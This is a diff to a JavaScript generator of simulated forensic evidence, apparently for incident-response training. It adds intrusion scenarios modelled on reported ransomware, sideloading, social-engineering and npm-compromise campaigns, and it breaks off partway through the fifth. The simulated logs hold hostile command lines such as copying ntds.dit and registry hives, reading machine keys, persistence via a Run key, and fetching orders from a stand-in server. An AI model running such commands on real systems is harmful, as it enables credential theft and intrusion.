@@ -55,7 +55,7 @@ window.JEB_SAMPLE = (() => {
   // that is left out, so say it for a file used after that), or when the name of the one set back was written.
   let story = [];
   const two = (n) => String(n).padStart(2, "0");
-  const add = (folder, name, bytes, created, changed = created, opened = "", flag = "", born = "") => story.push([folder, name, bytes, created, changed, opened, flag, born]);
+  const add = (folder, name, bytes, created, changed = created, opened = "", flag = "", born = "", was = "") => story.push([folder, name, bytes, created, changed, opened, flag, born, was]);
   const d = (day, time) => `2026-03-${two(day)} ${time}`;
   const clock = (hour) => `${two(hour)}:${between(10, 59)}:${between(10, 59)}`;
   const hex = (n = 8) => Array.from({ length: n }, () => "0123456789ABCDEF"[between(0, 15)]).join("");
@@ -63,10 +63,30 @@ window.JEB_SAMPLE = (() => {
   const J = "j.example", S = "s.sample", A = "Administrator", B = "svc_backup", BUILT = "2021-09-14 09:00:00";
   // The accounts, and the number Windows knows each by. Staff belong to the domain EXAMPLE, the rest to the machine.
   const M = "m.madeup", X = "support", MACHINE = [1234567890, 1234567891, 1234567892], STAFF = "S-1-5-21-1111111111-2222222222-3333333333-", OWN = `S-1-5-21-${MACHINE.join("-")}-`;
-  const SIDS = { [J]: STAFF + 1104, [S]: STAFF + 1105, [M]: STAFF + 1131, [A]: OWN + 500, [B]: OWN + 1001, [X]: OWN + 1002, SYSTEM: "S-1-5-18" };
+  // Accounts only the later stories have: two that an intruder makes in the domain, and one a firewall signs in with.
+  const DA = "backup_DA", EA = "backup_EA", L = "svc_ldap";
+  const SIDS = { [J]: STAFF + 1104, [S]: STAFF + 1105, [M]: STAFF + 1131, [A]: OWN + 500, [B]: OWN + 1001, [X]: OWN + 1002, SYSTEM: "S-1-5-18", [DA]: STAFF + 1201, [EA]: STAFF + 1202, [L]: STAFF + 1140 };
   const account = (who) => (SIDS[who] && SIDS[who].startsWith(STAFF) ? "EXAMPLE\\" : "FS01\\") + who;
   const home = (who) => "Users\\" + who, roam = (who) => home(who) + "\\AppData\\Roaming", local = (who) => home(who) + "\\AppData\\Local";
   const ran = (program, first, last = first) => add(PF, `${program.toUpperCase()}-${hex()}.pf`, between(4000, 60000), first, last);
+  // Where a program ran from, for a name that is in more than one place: the Prefetch file is told apart by it.
+  let from = new Map();
+  const ranAt = (folder, program, first, last = first) => { ran(program, first, last); from.set(story[story.length - 1][1], folder); };
+  // What encryption did to the shared files: every ``every``th one in the folders ``what`` names gets another
+  // ending, from ``time`` on, and each folder it touched gets a note. No random numbers.
+  let moved = new Map();
+  function lock(day, time, what, every, ending, note) {
+    const start = seconds(d(day, time)), noted = new Set();
+    let n = 0;
+    rows.forEach(([path]) => {
+      if (!what.test(path) || n++ % every) return;
+      const cut = path.lastIndexOf("\\"), folder = path.slice(3, cut), at = stampOf(start + Math.floor(moved.size / 3));
+      moved.set(path, [path.slice(cut + 1) + ending, at]);
+      if (!noted.has(folder)) { noted.add(folder); add(folder, note, 2900, at); }
+    });
+  }
+  // One file of the story that was encrypted.
+  const locked = (folder, name, bytes, created, when, ending) => add(folder, name + ending, bytes, created, when, "", "", "", name);
   const STARTUP = "\\Microsoft\\Windows\\Start Menu\\Programs\\Startup";
   const PORTAL = "inetpub\\wwwroot\\portal", COMPILED = W + "\\Microsoft.NET\\Framework64\\v4.0.30319\\Temporary ASP.NET Files\\portal\\3f9a1c07\\b21e88d4";
   const compiled = (when) => add(COMPILED, `App_Web_${hex().toLowerCase()}.dll`, between(8e3, 4e4), when);
@@ -733,6 +753,320 @@ window.JEB_SAMPLE = (() => {
         for (let i = 0; i < 26; i++) x.failed(at(9, "00:00:20") + i * 3600, B, "10.0.0.31");
       },
     },
+    // ---- The stories below are modelled on real intrusions of 2025 and 2026. Names, addresses and times are made up.
+    // They come after "full", so the seven above keep their random numbers.
+    {
+      id: "nemesiis", title: "One web request, then ransomware (NemesIIS)", days: "11 to 12 March",
+      line: "A flaw in ASP.NET lets one request run a program. Nothing is uploaded and nobody signs in. Modelled on reports of NemesIIS (CVE-2026-142748), December 2026.",
+      took: [12, 0, /^$/],
+      steps: [
+        ["Wed 11 Mar, 02:58", "An address outside sends data to the search page of the staff web site. The server answers with an error three times, then 200. The log keeps no more than that: no page is added and nobody signs in."],
+        ["02:59", "The web server's own process, w3wp.exe, starts cmd.exe and then the compiler vbc.exe."],
+        ["03:05", "Somebody looks around: whoami, hostname, ipconfig, tasklist, netstat, net user, route print. What two of the commands print goes to small files, which are deleted."],
+        ["03:20", "PowerShell reads the web site's machine keys from Web.config. With them requests can be forged even after the flaw is patched."],
+        ["03:40", "project.xml, payload.dat and task.xml are put in ProgramData\\DeviceHealth, a folder named to look like part of Windows."],
+        ["03:45", "A scheduled task, DeviceHealthCheck, is made under \\Microsoft\\Windows. As SYSTEM it starts Windows' own MSBuild on the project file. task.xml is then deleted."],
+        ["Thu 12 Mar, 00:50", "SQL Server is stopped with net stop."],
+        ["00:52", "The database backups, then finance and customer files, are renamed .sorry, and a README.md is left in each folder."],
+      ],
+      tell() {
+        const NET = W + "\\Microsoft.NET\\Framework64\\v4.0.30319", HEALTH = PD + "\\DeviceHealth", DBBACK = "Database backups";
+        server({ end: 13, web: [12, { 11: 12e6 }] });
+        for (const name of ["MSBuild.exe", "vbc.exe", "csc.exe"]) add(NET, name, 26e4, BUILT);
+        // A page was changed one morning the week before, and the site compiled it: the compiler under w3wp, as it should be.
+        compiled(d(5, "09:14:12")); ranAt(NET, "csc.exe", d(5, "09:14:11"));
+        ran("cmd.exe", "2023-01-01 10:02:00", d(12, "00:50:00")); ranAt(NET, "vbc.exe", d(11, "02:59:20"));
+        ["whoami.exe", "hostname.exe", "ipconfig.exe", "tasklist.exe", "netstat.exe", "net.exe", "route.exe"].forEach((program, i) => ran(program, d(11, `03:05:${two(5 + i * 8)}`), program === "net.exe" ? d(12, "00:50:00") : d(11, `03:05:${two(5 + i * 8)}`)));
+        for (const [n, time] of [[1, "03:05:47"], [2, "03:05:56"]]) add(HEALTH, `o_${n}.txt`, 1400, d(11, time), d(11, time), "", "gone", d(11, "03:09:00"));
+        ran("powershell.exe", "2023-01-01 10:00:00", d(11, "03:20:10"));
+        add(HEALTH, "project.xml", 4200, d(11, "03:40:05"));
+        add(HEALTH, "payload.dat", 38e4, d(11, "03:40:21"));
+        add(HEALTH, "task.xml", 2100, d(11, "03:40:36"), d(11, "03:40:36"), "", "gone", d(11, "03:47:10"));
+        add(TASKS + "\\Microsoft\\Windows\\DeviceHealth", "DeviceHealthCheck", 3200, d(11, "03:45:12"));
+        ranAt(NET, "msbuild.exe", d(11, "03:45:30"), d(12, "00:45:30"));
+        for (const day of [9, 10, 11]) locked(DBBACK, `portal_2026-03-${two(day)}.bak`, 24e7, d(day, "20:00:10"), d(12, `00:52:${10 + day}`), ".sorry");
+        add(DBBACK, "README.md", 2900, d(12, "00:52:30"));
+        lock(12, "00:53:00", /\\(Finance|Customers)\\/, 4, ".sorry", "README.md");
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\", net = "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\", web = sys + "inetsrv\\w3wp.exe", health = "C:\\ProgramData\\DeviceHealth\\";
+        x.actor = "SYSTEM";
+        // An ordinary morning: the site compiles a changed page.
+        x.process(at(5, "09:14:11"), "portal", net + "csc.exe", "csc.exe /t:library", web);
+        x.process(at(11, "02:59:05"), "portal", CMD, "cmd.exe /c ver", web);
+        x.process(at(11, "02:59:20"), "portal", net + "vbc.exe", "vbc.exe /t:library", web);
+        ["whoami", "hostname", "ipconfig /all", "tasklist", "netstat -ano", "net user", "route print"].forEach((command, i) =>
+          x.process(at(11, `03:05:${two(5 + i * 8)}`), "portal", sys + command.split(" ")[0] + ".exe", command, CMD));
+        x.process(at(11, "03:20:10"), "portal", sys + "WindowsPowerShell\\v1.0\\powershell.exe", "powershell.exe", CMD);
+        x.shell(at(11, "03:20:12"), "SYSTEM", "Get-Content C:\\inetpub\\wwwroot\\portal\\Web.config | Select-String machineKey");
+        // Who made the task is not in the reports. Here it is SYSTEM.
+        x.task("Microsoft\\Windows\\DeviceHealth\\DeviceHealthCheck", { who: "SYSTEM", command: net + "MSBuild.exe", args: health + "project.xml", trigger: "startup", hidden: true });
+        x.process(at(11, "03:45:30"), "SYSTEM", net + "MSBuild.exe", `MSBuild.exe ${health}project.xml`, sys + "svchost.exe");
+        x.process(at(12, "00:50:00"), "SYSTEM", sys + "net.exe", "net stop MSSQLSERVER /y", net + "MSBuild.exe");
+        const from = "198.51.100.88", page = "/Portal/Search.aspx";
+        x.served(10, [{ t: "11:20:14", ip: "192.0.2.201", method: "POST", page: "/Portal/Login.aspx", status: 500, times: 6, every: 3 }], 3000);
+        x.served(11, [{ t: "02:58:10", ip: from, method: "POST", page, status: 500, times: 3, every: 6 }, { t: "02:58:52", ip: from, method: "POST", page, status: 200 }, { t: "02:59:18", ip: from, method: "POST", page, status: 200 }], 3000);
+        x.served(12, [], 3000);
+      },
+    },
+    {
+      id: "installer", title: "A searched-for admin tool, then the domain (Akira)", days: "16 to 17 March",
+      line: "An administrator searches for a tool and takes it from a lookalike site. This server is also the domain controller. Modelled on reports of Bumblebee and Akira, 2025 and 2026.",
+      took: [17, 11, /\\(HR|Payroll|Finance)\\/],
+      steps: [
+        ["Mon 16 Mar, 09:10", "The administrator searches for ManageEngine OpManager, takes the top result, a lookalike site, and downloads its installer."],
+        ["09:12", "The installer puts the real program on, and beside it, in the administrator's Temp folder, a copy of Windows' consent.exe with a file msimg32.dll, which consent.exe loads. The installer is then deleted."],
+        ["14:10", "A second program, AdgNsy.exe, starts from the same folder and talks to an outside address."],
+        ["14:30", "Looking around the domain: systeminfo, nltest, whoami /groups, net group \"Domain Admins\"."],
+        ["15:00", "Two accounts named to look like backup accounts are made: backup_DA goes into Domain Admins and backup_EA into Enterprise Admins."],
+        ["Tue 17 Mar, 09:30", "backup_EA signs in by Remote Desktop from 10.0.0.31. wbadmin copies the domain's password database, ntds.dit, with the registry files, and RustDesk is installed and takes calls."],
+        ["11:00", "FileZilla is installed and sends about 75 GB to an outside server."],
+        ["21:40", "locker.exe encrypts the finance and customer folders: files end .akira and each folder gets akira_readme.txt."],
+      ],
+      tell() {
+        const TEMP = local(A) + "\\Temp\\OpManagerSetup", OPM = "Program Files\\ManageEngine\\OpManager\\bin", NTDS = W + "\\NTDS", COPY = PD + "\\WindowsImageBackup\\FS01\\Backup", ZIL = "Program Files\\FileZilla FTP Client";
+        server({ end: 18 });
+        add(NTDS, "ntds.dit", 48e6, "2022-02-02 09:00:00", d(17, "02:00:00"));
+        add(SYS, "consent.exe", 17e4, BUILT);
+        add(local(A) + "\\Google\\Chrome\\User Data\\Default", "History", 9e5, "2022-03-01 09:00:00", d(16, "09:11:00"));
+        add(home(A) + "\\Downloads", "ManageEngine_OpManager.msi", 21e7, d(16, "09:11:20"), d(16, "09:11:20"), "", "gone", d(16, "09:25:00"));
+        add(OPM, "OpManagerService.exe", 61e4, d(16, "09:12:30")); ran("opmanagerservice.exe", d(16, "09:13:40"), d(17, "09:00:00"));
+        add(TEMP, "consent.exe", 17e4, d(16, "09:12:41")); add(TEMP, "msimg32.dll", 9e5, d(16, "09:12:41")); add(TEMP, "AdgNsy.exe", 52e4, d(16, "09:12:42"));
+        ranAt(SYS, "consent.exe", d(10, "11:02:00"), d(10, "11:02:00")); ranAt(TEMP, "consent.exe", d(16, "09:13:02"), d(16, "09:13:02"));
+        ran("adgnsy.exe", d(16, "14:10:05"), d(17, "08:55:00"));
+        ["systeminfo.exe", "nltest.exe", "whoami.exe", "net.exe"].forEach((program, i) => ran(program, d(16, `14:30:${two(5 + i * 12)}`)));
+        profile(EA, d(17, "09:30:12"), d(17, "22:05:00"));
+        ran("mstsc.exe", "2025-02-02 10:00:00", "2026-02-11 10:00:00");
+        ran("wbadmin.exe", "2025-03-03 22:00:00", d(17, "09:41:00"));
+        add(COPY, "ntds.dit", 48e6, d(17, "09:41:30")); add(COPY, "SYSTEM", 18e6, d(17, "09:41:50")); add(COPY, "SECURITY", 4e4, d(17, "09:41:52"));
+        add("Program Files\\RustDesk", "rustdesk.exe", 22e6, d(17, "09:55:10")); ran("rustdesk.exe", d(17, "09:55:30"), d(17, "21:30:00"));
+        add(W + "\\ServiceProfiles\\LocalService\\AppData\\Roaming\\RustDesk\\log\\server", "rustdesk_rCURRENT.log", 2e4, d(17, "09:55:40"), d(17, "21:30:00"));
+        add(home(EA) + "\\Downloads", "FileZilla_win64-setup.exe", 12e6, d(17, "10:55:00"));
+        add(ZIL, "filezilla.exe", 4e6, d(17, "10:57:00")); add(ZIL, "fzsftp.exe", 8e5, d(17, "10:57:00"));
+        ran("filezilla.exe", d(17, "11:00:00"), d(17, "11:00:00")); ran("fzsftp.exe", d(17, "11:00:20"), d(17, "16:40:00"));
+        add(roam(EA) + "\\FileZilla", "recentservers.xml", 700, d(17, "11:00:10"), d(17, "16:40:00"));
+        add(PD, "locker.exe", 1e6, d(17, "21:38:00")); ran("locker.exe", d(17, "21:40:00"));
+        add(PD, "akira_readme.txt", 2900, d(17, "21:40:05"));
+        lock(17, "21:40:10", /\\(Finance|Customers)\\/, 4, ".akira", "akira_readme.txt");
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\", temp = `C:\\${local(A)}\\Temp\\OpManagerSetup\\`, msi = `C:\\${home(A)}\\Downloads\\ManageEngine_OpManager.msi`, zilla = "C:\\Program Files\\FileZilla FTP Client\\", CALL = "203.0.113.140";
+        x.actor = A;
+        x.owners = { "wbadmin.exe": EA, "filezilla.exe": EA, "fzsftp.exe": EA, "locker.exe": EA, "rustdesk.exe": "SYSTEM" };
+        // Ordinary: the nightly copy of the shared files is made with wbadmin, and a monitoring agent was installed by hand a while ago.
+        for (const day of [9, 10, 11, 12, 13]) x.process(at(day, "22:00:00"), "SYSTEM", sys + "wbadmin.exe", `wbadmin start backup -backupTarget:E: -include:"C:\\Example Ltd" -quiet`, sys + "svchost.exe");
+        x.msi(at(4, "14:05:00"), A, "Example Monitoring Agent", "3.2.0", "Example Software Ltd");
+        x.signIn(at(12, "10:05:12"), A, 10, "10.0.0.15"); x.session(A, at(12, "10:05:14"), at(12, "10:31:00"), "10.0.0.15");
+        x.search(A, at(16, "09:10:02"), "ManageEngine OpManager download");
+        x.visit(A, at(16, "09:10:30"), "https://opmanager-download.example.net/", "ManageEngine OpManager - Free download");
+        x.got(A, at(16, "09:11:14"), "https://opmanager-download.example.net/files/ManageEngine_OpManager.msi", 21e7);
+        x.process(at(16, "09:11:50"), A, sys + "msiexec.exe", `msiexec.exe /i "${msi}"`, DESKTOP);
+        x.msi(at(16, "09:12:40"), A, "ManageEngine OpManager", "12.8", "Zoho Corporation");
+        x.installed("ManageEngine OpManager", "12.8", "Zoho Corporation", at(16, "09:12:40"), "C:\\Program Files\\ManageEngine\\OpManager\\");
+        x.service("OpManagerService", "\"C:\\Program Files\\ManageEngine\\OpManager\\bin\\OpManagerService.exe\"", at(16, "09:12:35"), A, 2, "ManageEngine OpManager");
+        x.process(at(16, "09:13:02"), A, temp + "consent.exe", `"${temp}consent.exe"`, sys + "msiexec.exe");
+        x.process(at(16, "14:10:05"), A, temp + "AdgNsy.exe", `"${temp}AdgNsy.exe"`, temp + "consent.exe");
+        x.connected(at(16, "14:10:08"), A, temp + "AdgNsy.exe", CALL, 443);
+        x.sent(temp + "consent.exe", A, at(16, "09:13:05"), at(17, "09:00:00"), 9e6, 3e6);
+        x.sent(temp + "AdgNsy.exe", A, at(16, "14:10:08"), at(17, "08:55:00"), 14e6, 4e6);
+        for (const [time, name, command] of [["14:30:05", "systeminfo.exe", "systeminfo"], ["14:30:17", "nltest.exe", "nltest /dclist:example"], ["14:30:29", "whoami.exe", "whoami /groups"], ["14:30:41", "net.exe", "net group \"Domain Admins\" /domain"]])
+          x.process(at(16, time), A, sys + name, command, CMD);
+        x.domainAccount(DA, A, at(16, "15:00:04"), "Domain Admins", 512, 4728);
+        x.domainAccount(EA, A, at(16, "15:01:12"), "Enterprise Admins", 519, 4756);
+        x.signIn(at(17, "09:30:05"), EA, 10, "10.0.0.31"); x.session(EA, at(17, "09:30:12"), at(17, "22:05:00"), "10.0.0.31");
+        x.user(EA).hand.push("filezilla.exe", "locker.exe", "wbadmin.exe");
+        x.process(at(17, "09:41:00"), EA, sys + "wbadmin.exe", "wbadmin start backup -backupTarget:\\\\127.0.0.1\\C$\\ProgramData -include:C:\\Windows\\NTDS\\ntds.dit,C:\\Windows\\System32\\config\\SYSTEM,C:\\Windows\\System32\\config\\SECURITY -quiet", CMD);
+        x.service("RustDesk", "\"C:\\Program Files\\RustDesk\\rustdesk.exe\" --service", at(17, "09:55:20"), EA, 2, "RustDesk Service");
+        x.installed("RustDesk", "1.3.9", "Purslane Ltd", at(17, "09:55:20"), "C:\\Program Files\\RustDesk\\");
+        x.rustdesk([{ t: at(17, "10:02:00"), from: "198.51.100.91:52100" }, { t: at(17, "21:05:00"), from: "198.51.100.91:52988" }]);
+        x.got(EA, at(17, "10:54:30"), "https://downloads.example.com/FileZilla_win64-setup.exe", 12e6);
+        x.installed("FileZilla", "3.68.1", "Tim Kosse", at(17, "10:57:05"), zilla, EA);
+        x.filezilla(EA, [{ host: "203.0.113.141", port: 22, protocol: 1, user: "store" }]);
+        x.sent(zilla + "fzsftp.exe", EA, at(17, "11:00:20"), at(17, "16:40:00"), 75e9, 4e8);
+        x.process(at(17, "21:40:00"), EA, "C:\\ProgramData\\locker.exe", "locker.exe -p=\"C:\\Example Ltd\" -n=15", CMD);
+      },
+    },
+    // This one joins two reported campaigns. No report said what starts the program again, so here nothing does.
+    {
+      id: "helpdesk", title: "IT support calls on Teams (Quick Assist)", days: "19 March",
+      line: "A flood of mail, then a helpful call from \"IT\". Nobody breaks in: a person is talked into giving control. Modelled on reports of Teams calls, 2025 and 2026.",
+      took: [19, 10, /^$/],
+      steps: [
+        ["Thu 19 Mar, 10:00", "s.sample's mailbox fills with sign-up mail: Outlook takes in about 240 MB. A Teams call from \"IT support\" follows. Of the call the drive keeps only that Teams was running."],
+        ["10:14", "Quick Assist is started, and the caller is given control."],
+        ["10:17", "The browser opens a page made to look like the company's own, which asks for the mail password."],
+        ["10:20", "Update.msi is downloaded and installed into the profile under the name CrossDeviceService, then the download is deleted."],
+        ["10:21", "It puts a file hostfxr.dll beside a real Microsoft .NET program, which loads it when it starts."],
+        ["10:25", "The program looks up names of a type used for mail (MX) again and again: the orders come and go as DNS questions, not as web traffic."],
+        ["11:00", "By now Quick Assist has sent about 200 MB. Nothing that would start CrossDeviceService again is on this drive."],
+      ],
+      tell() {
+        const QA = "Program Files\\WindowsApps\\MicrosoftCorporationII.QuickAssist_2.0.32.0_x64__8wekyb3d8bbwe", APP = local(S) + "\\Microsoft\\CrossDeviceService";
+        server({ end: 20 });
+        add(QA, "QuickAssist.exe", 12e5, "2025-08-08 10:00:00");
+        // The help desk used Quick Assist on 3 March too, and Teams and Phone Link update themselves inside the profile.
+        ran("quickassist.exe", d(3, "14:02:00"), d(19, "10:14:05"));
+        add(local(S) + "\\Microsoft\\WindowsApps", "ms-teams.exe", 3e5, "2025-05-05 09:00:00", d(12, "08:41:00"));
+        ran("ms-teams.exe", "2025-05-05 09:05:00", d(19, "10:05:10"));
+        add(local(S) + "\\Microsoft\\PhoneLink\\1.25.0", "PhoneExperienceHost.exe", 9e5, d(10, "08:12:00"));
+        add(local(S) + "\\Microsoft\\Outlook", "s.sample@example.com.ost", 34e8, "2022-02-02 09:20:00", d(19, "10:12:00"));
+        add(home(S) + "\\Downloads", "Update.msi", 48e6, d(19, "10:19:50"), d(19, "10:19:50"), "", "gone", d(19, "10:30:40"));
+        add(APP, "CrossDeviceService.exe", 15e4, d(19, "10:20:31")); add(APP, "CrossDeviceService.dll", 21e4, d(19, "10:20:31"));
+        add(APP, "hostfxr.dll", 37e4, d(19, "10:21:02"));
+        ran("crossdeviceservice.exe", d(19, "10:21:30"));
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\", app = `C:\\${local(S)}\\Microsoft\\CrossDeviceService\\`, exe = app + "CrossDeviceService.exe", msi = `C:\\${home(S)}\\Downloads\\Update.msi`;
+        const qa = "C:\\Program Files\\WindowsApps\\MicrosoftCorporationII.QuickAssist_2.0.32.0_x64__8wekyb3d8bbwe\\QuickAssist.exe", edge = "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe";
+        x.actor = S;
+        x.user(S).hand.push("quickassist.exe", "crossdeviceservice.exe");
+        x.process(at(3, "14:02:00"), S, qa, `"${qa}"`, DESKTOP);
+        x.visit(S, at(19, "10:00:40"), "https://mail.example.com/inbox", "Inbox (487) - Confirm your subscription");
+        x.sent(edge, S, at(19, "10:00:00"), at(19, "10:12:00"), 2e6, 9e7);
+        x.sent("C:\\Program Files\\Microsoft Office\\root\\Office16\\outlook.exe", S, at(19, "10:00:00"), at(19, "10:30:00"), 1e6, 24e7);
+        x.process(at(19, "10:14:05"), S, qa, `"${qa}"`, DESKTOP);
+        x.sent(qa, S, at(19, "10:14:10"), at(19, "10:48:00"), 2.1e8, 14e6);
+        x.visit(S, at(19, "10:17:20"), "https://mail-filter.example.net/sso", "Example Ltd - Sign in to update your mail filter");
+        x.visit(S, at(19, "10:19:30"), "https://mail-filter.example.net/done", "Mail filter updated - install the fix");
+        x.got(S, at(19, "10:19:44"), "https://mail-filter.example.net/files/Update.msi", 48e6);
+        x.process(at(19, "10:20:05"), S, sys + "msiexec.exe", `msiexec.exe /i "${msi}" /qn`, DESKTOP);
+        x.msi(at(19, "10:20:36"), S, "CrossDeviceService", "1.25.0", "Example Signing Ltd");
+        x.installed("CrossDeviceService", "1.25.0", "Example Signing Ltd", at(19, "10:20:36"), app, S);
+        x.process(at(19, "10:21:30"), S, exe, `"${exe}"`, sys + "msiexec.exe");
+        for (let i = 0; i < 12; i++) x.looks(at(19, "10:25:00") + i * 97, S, exe, `${"kbxqmpzr".slice(i % 5)}${i}.sync.example.net`, "type: 15 mx.sync.example.net;");
+        x.sent(exe, S, at(19, "10:25:00"), at(19, "18:00:00"), 6e6, 4e6);
+      },
+    },
+    {
+      id: "package", title: "A developer's package install (npm)", days: "24 to 25 March",
+      line: "A library the project uses was published with something extra for a few hours. An ordinary install runs it. Modelled on reports of the npm axios compromise, March 2026.",
+      took: [24, 8, /^$/],
+      steps: [
+        ["Tue 24 Mar, 08:42", "j.example runs npm install in the shop-site project. A new dependency, example-crypto-helper, comes with it."],
+        ["08:42", "As part of installing, node runs the package's setup.js, which starts cmd.exe."],
+        ["08:42", "PowerShell is copied to ProgramData\\wt.exe, so that it looks like Windows Terminal."],
+        ["08:42", "A script in Temp, run with cscript, starts a PowerShell script with that copy. Both scripts delete themselves."],
+        ["08:42", "system.bat is left in ProgramData, and a Run value named MicrosoftUpdate starts it at every sign-in."],
+        ["08:43", "wt.exe calls an outside server on port 8000."],
+        ["08:44", "The package takes away its own traces: setup.js is deleted from node_modules."],
+        ["Wed 25 Mar, 08:55", "At the next sign-in system.bat runs and wt.exe asks the same server for more. No new file is written."],
+      ],
+      tell() {
+        const SITE = home(J) + "\\source\\shop-site", MOD = SITE + "\\node_modules", BAD = MOD + "\\example-crypto-helper", TEMP = local(J) + "\\Temp", TERM = "Program Files\\WindowsApps\\Microsoft.WindowsTerminal_1.22.0.0_x64__8wekyb3d8bbwe", CACHE = local(J) + "\\npm-cache\\_logs";
+        server({ end: 26 });
+        add("Program Files\\nodejs", "node.exe", 7e7, "2025-03-03 10:00:00");
+        add(roam(J) + "\\Microsoft\\Windows\\PowerShell\\PSReadLine", "ConsoleHost_history.txt", 900, "2025-03-03 10:20:00", d(24, "08:41:50"));
+        add(SITE, "package.json", 900, "2025-03-03 10:10:00", d(17, "09:05:00"));
+        add(SITE, "package-lock.json", 2e5, "2025-03-03 10:12:00", d(24, "08:42:40"));
+        // Ordinary installs: another package's install step runs node on 17 March.
+        add(MOD + "\\esbuild", "install.js", 1e4, d(17, "09:05:30"));
+        ran("node.exe", "2025-03-03 10:11:00", d(24, "08:42:12"));
+        add(CACHE, "2026-03-24T08_42_05_000Z-debug-0.log", 3e4, d(24, "08:42:05"), d(24, "08:42:44"));
+        add(MOD + "\\example-http", "package.json", 2100, d(24, "08:42:10"));
+        add(BAD, "package.json", 700, d(24, "08:42:11"), d(24, "08:44:02"));
+        add(BAD, "setup.js", 4200, d(24, "08:42:11"), d(24, "08:42:11"), "", "gone", d(24, "08:44:00"));
+        ran("cmd.exe", "2023-01-01 10:02:00", d(25, "08:55:04"));
+        add(PD, "wt.exe", 45e4, d(24, "08:42:17")); ranAt(PD, "wt.exe", d(24, "08:42:24"), d(25, "08:55:06"));
+        add(TERM, "wt.exe", 3e5, "2025-10-10 10:00:00"); ranAt(TERM, "wt.exe", "2025-10-10 10:05:00", d(19, "16:20:00"));
+        add(TEMP, "5810417.vbs", 1100, d(24, "08:42:19"), d(24, "08:42:19"), "", "gone", d(24, "08:42:33"));
+        add(TEMP, "5810417.ps1", 8600, d(24, "08:42:21"), d(24, "08:42:21"), "", "gone", d(24, "08:42:34"));
+        ran("cscript.exe", d(24, "08:42:20"));
+        add(PD, "system.bat", 320, d(24, "08:42:28"));
+      },
+      left(x) {
+        const sys = "C:\\Windows\\System32\\", node = "C:\\Program Files\\nodejs\\node.exe", npm = "C:\\Program Files\\nodejs\\node_modules\\npm\\bin\\npm-cli.js", term = "C:\\ProgramData\\wt.exe";
+        const temp = `C:\\${local(J)}\\Temp\\`, site = `C:\\${home(J)}\\source\\shop-site`, host = "updates.example.net", address = "198.51.100.140";
+        x.actor = J;
+        x.user(J).hand.push("cmd.exe", "node.exe", "wt.exe");
+        x.history(J, ["cd source\\shop-site", "git pull", "npm install", "npm run dev"]);
+        x.process(at(17, "09:05:20"), J, node, `"${node}" "${npm}" install`, CMD);
+        x.process(at(17, "09:05:31"), J, node, "node install.js", CMD);
+        x.process(at(24, "08:42:05"), J, node, `"${node}" "${npm}" install`, CMD);
+        x.process(at(24, "08:42:12"), J, node, "node setup.js", node);
+        x.process(at(24, "08:42:14"), J, CMD, `cmd.exe /d /s /c "cd ${site}"`, node);
+        x.process(at(24, "08:42:17"), J, CMD, `cmd.exe /c copy ${sys}WindowsPowerShell\\v1.0\\powershell.exe ${term}`, node);
+        x.process(at(24, "08:42:20"), J, sys + "cscript.exe", `cscript.exe //nologo ${temp}5810417.vbs`, CMD);
+        x.process(at(24, "08:42:24"), J, term, `${term} -File ${temp}5810417.ps1`, sys + "cscript.exe");
+        x.shell(at(24, "08:42:26"), J, "Set-Content C:\\ProgramData\\system.bat 'rem made up'");
+        x.starts(J, "MicrosoftUpdate", "C:\\ProgramData\\system.bat", at(24, "08:42:30"));
+        x.looks(at(24, "08:43:01"), J, term, host, address + ";");
+        x.connected(at(24, "08:43:02"), J, term, address, 8000, host);
+        x.sent(term, J, at(24, "08:43:02"), at(24, "17:30:00"), 9e6, 3e6);
+        x.signIn(at(25, "08:54:50"), J, 2, "127.0.0.1", "FS01");
+        x.process(at(25, "08:55:04"), J, CMD, "cmd.exe /c \"C:\\ProgramData\\system.bat\"", DESKTOP);
+        x.process(at(25, "08:55:06"), J, term, `${term} -WindowStyle Hidden`, CMD);
+        x.shell(at(25, "08:55:08"), J, `Invoke-RestMethod http://${host}:8000/start`);
+        x.connected(at(25, "08:55:09"), J, term, address, 8000, host);
+        x.sent(term, J, at(25, "08:55:09"), at(25, "17:30:00"), 5e6, 2e6);
+      },
+    },
+    {
+      id: "backup", title: "A VPN sign-in, then the backups (Akira)", days: "22 March",
+      line: "An account the firewall uses is signed in with from the VPN, on the backup server. Passwords, copies out, then nothing left to restore. Modelled on reports of SonicWall and Akira, 2025.",
+      took: [22, 2, /\\(HR|Payroll|Finance)\\/],
+      steps: [
+        ["Sun 22 Mar, 01:05", "svc_ldap, an account for the firewall that nobody types in, signs in by Remote Desktop from 10.212.134.201, in the VPN's range, for the first time."],
+        ["01:20", "An OpenSSH server is installed from an .msi in ProgramData, and AnyDesk is set up as a service."],
+        ["01:35", "A script, veeam-get-creds.ps1, reads the passwords the backup program has stored. It is then deleted."],
+        ["02:10", "Two drivers, rwdrv.sys and hlpdrv.sys, are put in a Temp folder and set up as services. Such drivers are used to stop security software."],
+        ["02:15", "Defender is switched off."],
+        ["02:30", "WinRAR packs the HR, payroll and finance folders and FileZilla sends the archive out."],
+        ["03:12", "The backup files are deleted, the Security and System logs are cleared and the shadow copies removed. Copies of the two logs from the evening before are still with the backup agent."],
+        ["03:20", "locker.exe encrypts files, which end .akira, with akira_readme.txt in each folder."],
+      ],
+      tell() {
+        const TEMP = local(L) + "\\Temp", ZIL = "Program Files\\FileZilla FTP Client", VBK = "Backups\\Veeam\\Nightly", VEEAM = PD + "\\Veeam\\Backup", SSH = "Program Files\\OpenSSH";
+        server({ end: 23, cleared: d(22, "03:12:05"), saved: d(21, "18:05:00") });
+        profile(L, d(22, "01:05:40"), d(22, "03:30:00"));
+        add("Program Files\\Veeam\\Backup and Replication\\Backup", "Veeam.Backup.Service.exe", 4e6, "2024-02-02 17:30:00");
+        add(VEEAM, "Svc.VeeamBackup.log", 8e6, "2024-02-02 17:40:00", d(22, "03:10:00"));
+        add(PD, "OpenSSH-Win64.msi", 5e6, d(22, "01:19:30")); add(SSH, "sshd.exe", 9e5, d(22, "01:20:10")); ran("sshd.exe", d(22, "01:20:30"), d(22, "03:25:00"));
+        add("Program Files (x86)\\AnyDesk", "AnyDesk.exe", 53e5, d(22, "01:23:00")); ran("anydesk.exe", d(22, "01:23:20"), d(22, "03:28:00"));
+        add(PD, "veeam-get-creds.ps1", 3100, d(22, "01:34:40"), d(22, "01:34:40"), "", "gone", d(22, "01:48:00"));
